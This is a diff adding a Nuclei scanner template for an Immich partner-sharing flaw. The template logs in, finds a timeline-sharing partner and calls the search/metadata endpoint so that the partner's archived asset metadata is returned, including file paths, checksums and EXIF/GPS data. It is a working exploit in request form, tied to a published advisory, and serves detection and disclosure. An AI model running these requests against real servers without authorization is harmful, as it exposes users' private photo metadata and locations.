@@ -1,0 +1,100 @@
+id: immich-partner-archive-metadata-disclosure
+
+info:
+  name: Immich - Partner Archive Metadata Disclosure
+  author: Hebing123
+  severity: medium
+  description: |
+    Immich partner sharing is intended to expose only non-archived assets. In v3.4.2 the search service adds every partner with timeline sharing enabled to the search scope for all visibilities except locked, so POST /api/search/metadata returns the sharer's archived asset metadata (original path, file name, checksum, description and EXIF/GPS) to the partner. This template logs in, selects a timeline-enabled partner and requires an archived asset owned by that partner.
+  reference:
+    - https://github.com/advisories/GHSA-mrv9-46r7-q24w
+    - https://github.com/Hebing123/cve/issues/98
+    - https://github.com/immich-app/immich
+  classification:
+    cwe-id: CWE-200,CWE-863
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:N
+    cvss-score: 4.3
+  metadata:
+    max-request: 3
+    vendor: immich
+    product: immich
+    verified: true
+  tags: immich,partner,archive,exposure,authorization,metadata,vuln
+
+variables:
+  username: "user@example.com"
+  password: "password"
+
+flow: http(1) && http(2) && http(3)
+
+http:
+  - raw:
+      - |
+        POST /api/auth/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"email":"{{username}}","password":"{{password}}"}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 201'
+          - 'contains(body, "accessToken")'
+        condition: and
+        internal: true
+
+    extractors:
+      - type: json
+        name: token
+        part: body
+        json:
+          - '.accessToken'
+        internal: true
+
+  - raw:
+      - |
+        GET /api/partners?direction=shared-with HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+        x-immich-user-token: {{token}}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(body, "\"inTimeline\":true")'
+        condition: and
+        internal: true
+
+    extractors:
+      - type: json
+        name: partner_id
+        part: body
+        json:
+          - 'first(.[] | select(.inTimeline == true) | .id)'
+        internal: true
+
+  - raw:
+      - |
+        POST /api/search/metadata HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        x-immich-user-token: {{token}}
+
+        {"filter":{"visibility":{"in":["archive"]}},"withExif":true,"size":100}
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: body
+        words:
+          - '"visibility":"archive"'
+          - '"isArchived":true'
+        condition: and
+
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(body, "\"ownerId\":\"" + partner_id + "\"")'
+        condition: and
